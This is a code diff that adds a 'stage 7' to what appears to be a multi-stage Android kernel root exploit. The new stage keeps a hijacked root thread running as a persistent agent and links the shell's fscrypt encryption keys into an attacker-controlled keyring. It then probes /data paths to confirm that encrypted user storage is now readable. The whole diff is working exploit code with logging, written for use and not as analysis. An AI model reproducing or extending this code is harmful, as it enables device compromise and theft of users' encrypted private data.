@@ -35,6 +35,7 @@
 #include "x27_ks.h"
 #include "target_x27.h"
 
+#include <dirent.h>
 #include <fcntl.h>
 #include <signal.h>
 #include <sys/prctl.h>
@@ -1154,6 +1155,41 @@ static volatile int g_s6_rootgo = 0, g_s6_t_done = 0;
 static volatile int g_s6_t_uid = -1, g_s6_t_euid = -1, g_s6_t_gid = -1;
 static volatile int g_s6_t_suid_ret = -99, g_s6_t_suid_err = 0;
 
+/* ---- stage 7: fscrypt keyring handoff + root T agent ----------------------
+ * T (carrier thread, cred = copy of init_cred made by its setuid(0), pid 0,
+ * kernel domain which is permissive via stage 6d) creates its own session
+ * keyring K2 and opens perms; main (shell creds) uses KEYCTL_SEARCH from its
+ * own session keyring (possessor view) / KEYCTL_LINK to link the shell
+ * fscrypt keyring (which contains the logon keys) into K2.  T then probes
+ * /data paths before/after to prove CE storage becomes readable.
+ * T stays in s7_t_loop() forever as a root agent for later broker stages. */
+#define S7_MAX_KEY      16
+struct s7_probe_res {
+    int ret;            /* 0 = open/opendir ok, -1 = failed */
+    int err;            /* errno of failed open/opendir */
+    int len;            /* read bytes (file) or entry count (dir), -1 on error */
+    char buf[160];      /* file head or comma-joined first entries */
+};
+static volatile int g_s7_cmd = 0;        /* 1 = keyprep, 2 = verify after link */
+static volatile int g_s7_prep_done = 0;
+static volatile int g_s7_verify_done = 0;
+static volatile int g_s7_k2 = -1;
+static volatile int g_s7_n = 0;
+static int32_t g_s7_ser[S7_MAX_KEY];
+static int g_s7_drc[S7_MAX_KEY], g_s7_derr[S7_MAX_KEY];
+static char g_s7_type[S7_MAX_KEY][32];
+static char g_s7_desc[S7_MAX_KEY][128];
+static int g_s7_search[S7_MAX_KEY][3], g_s7_search_err[S7_MAX_KEY][3];
+static int g_s7_mlink[S7_MAX_KEY], g_s7_mlink_err[S7_MAX_KEY];
+static int g_s7_t_sess = -1, g_s7_t_read_n = -1, g_s7_t_childn = -1;
+static int32_t g_s7_t_child[S7_MAX_KEY];
+static int g_s7_uid = -1, g_s7_euid = -1, g_s7_gid = -1;
+static char g_s7_ctx[64];
+static struct s7_probe_res g_s7_pre[3], g_s7_post[3];
+static const char *const g_s7_paths[3] = {
+    "/data/system/packages.xml", "/data/data", "/data/misc/vold"
+};
+
 static void s6_build_payload(uint8_t *pg, uint64_t S) {
     s3o_build_payload(pg, S);   /* oracle layout + optional probe lock */
     for (int i = 0; i < S6_NSLOT; i++)
@@ -1242,6 +1278,136 @@ static uint64_t s6_le64(const uint8_t *p) {
     return v;
 }
 
+/* ---- stage 7 T-side helpers (run on carrier root thread) ---------------- */
+static void s7_t_probes(struct s7_probe_res out[3]) {
+    for (int i = 0; i < 3; i++) {
+        struct s7_probe_res *r = &out[i];
+        memset(r, 0, sizeof *r);
+        errno = 0;
+        if (i == 0) {
+            int fd = open(g_s7_paths[i], O_RDONLY);
+            if (fd < 0) { r->ret = -1; r->err = errno; continue; }
+            r->ret = 0;
+            ssize_t n = read(fd, r->buf, sizeof(r->buf) - 1);
+            if (n < 0) { r->len = -1; r->err = errno; }
+            else { r->len = (int)n; r->buf[n] = 0; }
+            close(fd);
+        } else {
+            DIR *d = opendir(g_s7_paths[i]);
+            if (!d) { r->ret = -1; r->err = errno; continue; }
+            r->ret = 0;
+            int off = 0, cnt = 0;
+            struct dirent *de;
+            while ((de = readdir(d)) != NULL && cnt < 8) {
+                int m = snprintf(r->buf + off, sizeof(r->buf) - (size_t)off,
+                                 "%s%s", cnt ? "," : "", de->d_name);
+                if (m > 0) off += m;
+                if (off >= (int)sizeof(r->buf) - 1) break;
+                cnt++;
+            }
+            r->len = cnt;
+            closedir(d);
+        }
+    }
+}
+
+static void s7_t_keyprep(void) {
+    /* baseline probes with root creds but WITHOUT fscrypt keys */
+    s7_t_probes(g_s7_pre);
+    errno = 0;
+    long j = syscall(__NR_keyctl, 1 /*JOIN_SESSION_KEYRING*/, 0, 0, 0, 0);
+    int je = errno;
+    errno = 0;
+    long k2 = syscall(__NR_keyctl, 0 /*GET_KEYRING_ID*/, -3, 0, 0, 0);
+    int k2e = errno;
+    errno = 0;
+    long sp = syscall(__NR_keyctl, 5 /*SETPERM*/, k2, 0x3f3f3f3fL, 0, 0);
+    int spe = errno;
+    g_s7_k2 = (int)k2;
+    int n = g_s7_n;
+    for (int i = 0; i < n && i < S7_MAX_KEY; i++) {
+        char d[192];
+        memset(d, 0, sizeof d);
+        errno = 0;
+        long dr = syscall(__NR_keyctl, 6 /*DESCRIBE*/, (long)g_s7_ser[i],
+                          (long)d, (long)(sizeof(d) - 1), 0);
+        g_s7_drc[i] = (int)dr;
+        g_s7_derr[i] = (dr < 0) ? errno : 0;
+        g_s7_type[i][0] = 0;
+        g_s7_desc[i][0] = 0;
+        if (dr >= 0) {
+            char *p1 = strchr(d, ';');
+            char *p2 = p1 ? strchr(p1 + 1, ';') : NULL;
+            char *p3 = p2 ? strchr(p2 + 1, ';') : NULL;
+            char *p4 = p3 ? strchr(p3 + 1, ';') : NULL;
+            if (p1) {
+                size_t tl = (size_t)(p1 - d);
+                if (tl > 31) tl = 31;
+                memcpy(g_s7_type[i], d, tl);
+                g_s7_type[i][tl] = 0;
+            }
+            if (p4 && p4[1]) {
+                strncpy(g_s7_desc[i], p4 + 1, sizeof(g_s7_desc[i]) - 1);
+                g_s7_desc[i][sizeof(g_s7_desc[i]) - 1] = 0;
+            }
+        }
+    }
+    printf("[s7] T keyprep join=%ld/%d k2=%ld/%d setperm=%ld/%d n=%d t=%llums\n",
+           j, je, k2, k2e, sp, spe, n, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+}
+
+static void s7_t_verify(void) {
+    g_s7_uid = (int)syscall(__NR_getuid);
+    g_s7_euid = (int)syscall(__NR_geteuid);
+    g_s7_gid = (int)syscall(__NR_getgid);
+    memset(g_s7_ctx, 0, sizeof g_s7_ctx);
+    int cfd = open("/proc/self/attr/current", O_RDONLY);
+    if (cfd >= 0) {
+        int n = (int)read(cfd, g_s7_ctx, sizeof(g_s7_ctx) - 1);
+        if (n > 0) g_s7_ctx[n] = 0;
+        close(cfd);
+    }
+    errno = 0;
+    long ms = syscall(__NR_keyctl, 0 /*GET_KEYRING_ID*/, -3, 0, 0, 0);
+    int mse = errno;
+    g_s7_t_sess = (int)ms;
+    g_s7_t_read_n = -2;
+    g_s7_t_childn = 0;
+    if (ms >= 0) {
+        int32_t ids[S7_MAX_KEY];
+        memset(ids, 0, sizeof ids);
+        long n = syscall(__NR_keyctl, 11 /*READ*/, ms, (long)ids, sizeof ids, 0);
+        g_s7_t_read_n = (int)n;
+        if (n > 0 && (n % 4) == 0) {
+            int cnt = (int)(n / 4);
+            if (cnt > S7_MAX_KEY) cnt = S7_MAX_KEY;
+            g_s7_t_childn = cnt;
+            for (int i = 0; i < cnt; i++) g_s7_t_child[i] = ids[i];
+        }
+    }
+    s7_t_probes(g_s7_post);
+    printf("[s7] T verify uid=%d euid=%d gid=%d ctx='%s' sess=%d/%d readn=%d childn=%d t=%llums\n",
+           g_s7_uid, g_s7_euid, g_s7_gid, g_s7_ctx, (int)ms, mse,
+           g_s7_t_read_n, g_s7_t_childn,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+}
+
+static void s7_t_loop(void) {
+    for (;;) {
+        int c = __atomic_load_n(&g_s7_cmd, __ATOMIC_ACQUIRE);
+        if (c >= 1 && !__atomic_load_n(&g_s7_prep_done, __ATOMIC_ACQUIRE)) {
+            s7_t_keyprep();
+            __atomic_store_n(&g_s7_prep_done, 1, __ATOMIC_RELEASE);
+        } else if (c >= 2 && !__atomic_load_n(&g_s7_verify_done, __ATOMIC_ACQUIRE)) {
+            s7_t_verify();
+            __atomic_store_n(&g_s7_verify_done, 1, __ATOMIC_RELEASE);
+        }
+        usleep(1000);
+    }
+}
+
 /* waiter thread that, after stamping round 0, waits for a carrier command and
  * then re-enters FUTEX_WAIT_REQUEUE_PI at the same stack depth so the kernel
  * writes waiter->task = current at the address learned from round 0.  It then
@@ -1313,7 +1479,9 @@ static void *s6_combo_waiter_fn(void *arg) {
     __atomic_store_n(&g_s6_t_suid_ret, (int)rs, __ATOMIC_RELAXED);
     __atomic_store_n(&g_s6_t_suid_err, rse, __ATOMIC_RELAXED);
     __atomic_store_n(&g_s6_t_done, 1, __ATOMIC_RELEASE);
-    for (;;) pause();
+    /* stay alive as the root agent; service stage 7 keyring handoff and
+     * (later stages) root broker commands from main */
+    s7_t_loop();
     return NULL;
 }
 
@@ -1665,6 +1833,158 @@ static int s6d_stage(uint64_t S) {
     return 0;
 }
 
+/* stage 7 main side: collect shell session keyring -> T keyprep (creates K2,
+ * describes children) -> main SEARCH/LINK shell keys into K2 -> T verify /data. */
+static int s7_stage(void) {
+    printf("[s7] start t=%llums\n", (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    errno = 0;
+    long sess = syscall(__NR_keyctl, 0 /*GET_KEYRING_ID*/, -3, 0, 0, 0);
+    int se = errno;
+    g_s7_n = 0;
+    long rn = -1;
+    if (sess >= 0) {
+        int32_t ids[S7_MAX_KEY];
+        memset(ids, 0, sizeof ids);
+        errno = 0;
+        rn = syscall(__NR_keyctl, 11 /*READ*/, sess, (long)ids, sizeof ids, 0);
+        if (rn > 0 && (rn % 4) == 0) {
+            int n = (int)(rn / 4);
+            if (n > S7_MAX_KEY) n = S7_MAX_KEY;
+            g_s7_n = n;
+            for (int i = 0; i < n; i++) g_s7_ser[i] = ids[i];
+        }
+    }
+    printf("[s7] shell sess=%ld/%d read=%ld n=%d\n", sess, se, rn, (int)g_s7_n);
+    fflush(stdout);
+    if (sess >= 0) {
+        char d[192];
+        memset(d, 0, sizeof d);
+        errno = 0;
+        long dr = syscall(__NR_keyctl, 6 /*DESCRIBE*/, sess, (long)d,
+                          sizeof(d) - 1, 0);
+        int dre = errno;
+        printf("[s7] shell _ses describe=%ld/%d '%s'\n", dr, dre,
+               dr >= 0 ? d : "");
+        fflush(stdout);
+        int n = g_s7_n;
+        for (int i = 0; i < n; i++) {
+            memset(d, 0, sizeof d);
+            errno = 0;
+            long dr2 = syscall(__NR_keyctl, 6, (long)g_s7_ser[i], (long)d,
+                               sizeof(d) - 1, 0);
+            int dre2 = errno;
+            printf("[s7] shell child[%d] ser=%d describe=%ld/%d '%s'\n",
+                   i, g_s7_ser[i], dr2, dre2, dr2 >= 0 ? d : "");
+        }
+        fflush(stdout);
+    }
+    /* 1) T: baseline probes, JOIN_SESSION_KEYRING -> K2, SETPERM, DESCRIBE */
+    __atomic_store_n(&g_s7_cmd, 1, __ATOMIC_RELEASE);
+    int i;
+    for (i = 0; i < 5000 && !__atomic_load_n(&g_s7_prep_done, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s7_prep_done, __ATOMIC_ACQUIRE)) {
+        printf("[s7] T keyprep TIMEOUT\n");
+        fflush(stdout);
+        return 1;
+    }
+    int k2 = __atomic_load_n(&g_s7_k2, __ATOMIC_ACQUIRE);
+    int n = g_s7_n;
+    printf("[s7] T keyprep done k2=%d pre:", k2);
+    for (i = 0; i < 3; i++)
+        printf(" [%d]%d/%d/%d", i, g_s7_pre[i].ret, g_s7_pre[i].err,
+               g_s7_pre[i].len);
+    printf("\n");
+    fflush(stdout);
+    /* 2) main: SEARCH (possessor lookup, also links into dest K2) + LINK */
+    int any_link = 0;
+    for (int k = 0; k < n; k++) {
+        printf("[s7] child[%d] ser=%d T_describe=%d/%d type='%s' desc='%s'\n",
+               k, g_s7_ser[k], g_s7_drc[k], g_s7_derr[k], g_s7_type[k],
+               g_s7_desc[k]);
+        if (g_s7_drc[k] >= 0 && g_s7_type[k][0] && g_s7_desc[k][0] && k2 > 0) {
+            static const int specs[3] = { -3, -5, -4 };
+            for (int s = 0; s < 3; s++) {
+                errno = 0;
+                long sr = syscall(__NR_keyctl, 10 /*SEARCH*/, specs[s],
+                                  (long)g_s7_type[k], (long)g_s7_desc[k], k2);
+                int sre = errno;
+                g_s7_search[k][s] = (int)sr;
+                g_s7_search_err[k][s] = (sr < 0) ? sre : 0;
+                printf("[s7] SEARCH spec=%d type='%s' desc='%s' ->k2 r=%ld/%d\n",
+                       specs[s], g_s7_type[k], g_s7_desc[k], sr,
+                       sr < 0 ? sre : 0);
+                if (sr >= 0) any_link = 1;
+            }
+        }
+        if (k2 > 0) {
+            errno = 0;
+            long lr = syscall(__NR_keyctl, 8 /*LINK*/, (long)g_s7_ser[k], k2,
+                              0, 0);
+            int lre = errno;
+            g_s7_mlink[k] = (int)lr;
+            g_s7_mlink_err[k] = (lr < 0) ? lre : 0;
+            printf("[s7] LINK ser=%d -> k2=%d r=%ld/%d\n", g_s7_ser[k], k2, lr,
+                   lr < 0 ? lre : 0);
+            if (lr >= 0) any_link = 1;
+        }
+    }
+    if (n == 0 && k2 > 0) {
+        static const int specs[3] = { -3, -5, -4 };
+        for (int s = 0; s < 3; s++) {
+            errno = 0;
+            long sr = syscall(__NR_keyctl, 10, specs[s], (long)"keyring",
+                              (long)"fscrypt", k2);
+            int sre = errno;
+            printf("[s7] fallback SEARCH spec=%d keyring/fscrypt ->k2 r=%ld/%d\n",
+                   specs[s], sr, sr < 0 ? sre : 0);
+            if (sr >= 0) any_link = 1;
+        }
+    }
+    fflush(stdout);
+    usleep(300000); /* let keyring links become visible to request_key */
+    /* 3) T: verify creds + keyring children + /data probes */
+    __atomic_store_n(&g_s7_cmd, 2, __ATOMIC_RELEASE);
+    for (i = 0; i < 5000 && !__atomic_load_n(&g_s7_verify_done, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s7_verify_done, __ATOMIC_ACQUIRE)) {
+        printf("[s7] T verify TIMEOUT\n");
+        fflush(stdout);
+        return 2;
+    }
+    printf("[s7] T verify uid=%d euid=%d gid=%d ctx='%s' sess=%d readn=%d childn=%d\n",
+           g_s7_uid, g_s7_euid, g_s7_gid, g_s7_ctx, g_s7_t_sess,
+           g_s7_t_read_n, g_s7_t_childn);
+    for (int p = 0; p < 3; p++) {
+        struct s7_probe_res *a = &g_s7_pre[p], *b = &g_s7_post[p];
+        printf("[s7] probe[%d] %s pre=%d/%d/%d post=%d/%d/%d\n", p,
+               g_s7_paths[p], a->ret, a->err, a->len, b->ret, b->err, b->len);
+        if (b->ret == 0 && b->len > 0) {
+            int pl = b->len;
+            if (pl > (int)sizeof(b->buf)) pl = (int)sizeof(b->buf);
+            printf("[s7]   post: '%.*s'\n", pl > 96 ? 96 : pl, b->buf);
+        }
+    }
+    fflush(stdout);
+    int key_ok = (k2 > 0 && any_link && g_s7_t_childn > 0 &&
+                  g_s7_uid == 0 && g_s7_euid == 0);
+    int fs_ok = (g_s7_post[1].ret == 0 && g_s7_post[1].len > 0) ||
+                (g_s7_post[2].ret == 0 && g_s7_post[2].len > 0);
+    printf("[s7] KEYRING_%s (k2=%d links=%d tchild=%d) FS_%s (pre data[1]=%d/%d "
+           "post data[1]=%d/%d data[2]=%d/%d) t=%llums\n",
+           key_ok ? "OK" : "FAIL", k2, any_link, g_s7_t_childn,
+           fs_ok ? "OK" : "FAIL",
+           g_s7_pre[1].ret, g_s7_pre[1].err,
+           g_s7_post[1].ret, g_s7_post[1].err,
+           g_s7_post[2].ret, g_s7_post[2].err,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (!key_ok) return 3;
+    if (!fs_ok) return 4;
+    return 0;
+}
+
 static int s6_task_leak(uint64_t S, uint64_t combo_waiter) {
     if (!combo_waiter) {
         printf("[s6l] no combo waiter address\n");
@@ -1787,6 +2107,11 @@ static int stage6_root(uint64_t S) {
         if (rc) return rc;
         rc = s6d_stage(S);
         printf("[s6d] stage rc=%d t=%llums\n", rc,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (rc) return rc;
+        rc = s7_stage();
+        printf("[s7] stage rc=%d t=%llums\n", rc,
                (unsigned long long)(now_ms() - g_t0));
         fflush(stdout);
         if (rc) return rc;
